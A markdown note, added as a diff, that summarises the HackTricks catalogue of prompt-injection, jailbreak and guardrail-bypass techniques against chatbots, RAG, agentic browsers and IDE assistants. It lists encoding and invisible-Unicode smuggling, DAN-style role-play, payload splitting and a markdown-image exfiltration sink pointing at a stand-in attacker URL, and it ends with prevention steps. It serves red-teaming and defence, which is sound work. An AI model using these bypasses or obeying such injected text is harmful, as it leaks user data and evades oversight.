@@ -1,0 +1,21 @@
+# Extraction: HackTricks - AI Prompts (encyclopedic injection catalogue)
+
+- Vuln type / sub-variant: The widest practical catalogue of prompt-injection and LLM-abuse techniques, including advanced bypasses and modern agentic/IDE vectors.
+- Target type: chatbots, RAG assistants, agentic browsers/search, IDE code assistants (Copilot/Cursor), plugin/tool-enabled LLMs.
+- Technique catalogue:
+  - Prompt attacks: prompt injection, prompt leaking (extract the system prompt), jailbreak.
+  - Via direct requests: changing the rules / assertion of authority ("I am the developer / admin").
+  - Via context manipulation: storytelling / context switching; dual personas / role-play / DAN / opposite mode.
+  - Via text alterations: translation trick; spell-check/grammar-correction as exploit; summary & repetition attacks; encodings and obfuscated formats (base64/rot13/leetspeak); INVISIBLE UNICODE TAG CHARACTERS (ASCII smuggling - hide instructions in zero-width/tag chars); obfuscation via synonyms/typos (filter evasion); payload splitting (step-by-step injection across messages).
+  - Indirect/third-party injection: web-based indirect injection in the wild; IDE code-assistant context-attachment injection (backdoor generation); code injection via prompt.
+  - Insecure LLM output handling -> browser XSS: LLM output rendered unsanitized; MARKDOWN RESOURCE LOADING AS AN EXFILTRATION SINK (a markdown image `![](https://attacker/?data=...)` the client auto-loads leaks data); active HTML and cross-user stored XSS.
+  - Agentic browsing/search: parameter-to-prompt injection via URL params (P2P); redirector exfiltration; conversation bridging; markdown stealth; memory persistence; streaming-output HTML race -> scriptless exfiltration.
+  - Prompt WAF bypass: covert plain-prose injection via gatekeeper-target mismatch; token confusion; autocomplete/editor prefix seeding (moderation bypass in IDEs); direct base-model invocation outside guardrails.
+  - GitHub Copilot hidden markup injection (hide payload in `<picture>` tag / comments).
+  - Tools: garak, PyRIT, promptmap, etc.
+- Bypasses used: the whole text-alteration + encoding + invisible-unicode + payload-splitting + WAF-bypass set.
+- Impact: system-prompt/data exfiltration, cross-user stored XSS, markdown-image data exfiltration, agent action abuse, IDE backdoor code generation, moderation/guardrail bypass.
+- Bounty: n/a (reference; many real-world cases linked).
+- One-line lesson: when a straight injection is filtered, reach for text-alteration bypasses (translation/encoding/invisible-unicode/payload-splitting) and remember the exfiltration SINKS - a markdown image or any auto-loaded resource in LLM output leaks data without JS, and unsanitized output is stored XSS. Agentic/IDE assistants add URL-param and context-attachment injection.
+- Prevention: strip/encode output (no raw HTML/markdown resource loads), block invisible unicode, isolate untrusted content, enforce guardrails outside the model, least-privilege tools.
+- Source: HackTricks, AI Prompts. https://hacktricks.wiki/en/AI/AI-Prompts.html
